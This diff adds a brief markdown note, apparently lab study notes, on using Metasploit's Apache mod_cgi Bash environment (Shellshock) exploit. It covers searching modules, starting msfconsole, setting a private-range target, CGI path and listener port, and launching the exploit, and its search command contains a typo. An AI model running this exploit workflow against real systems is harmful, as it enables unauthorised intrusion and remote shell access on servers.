@@ -1,0 +1,34 @@
+
+
+##Searching Metasploit
+````
+find /usr/share/metasploit-framework/modules "cgi" | grep "apache" | gerep "cgi"
+````
+
+## Starting Framework
+
+````
+msfconsole
+````
+## Exploiting
+
+## Choosing an exploit
+
+````
+use exploit/multi/http/apache_mod_cgi_bash_env_exec
+````
+
+## Changing Options & Starting Exploit
+
+````
+# To show module and payload options
+options
+
+# How to set those options
+set rhosts 10.0.5.23
+set targeturi /cgi-bin/status
+set lport 443
+
+# starting exploit
+exploit
+````
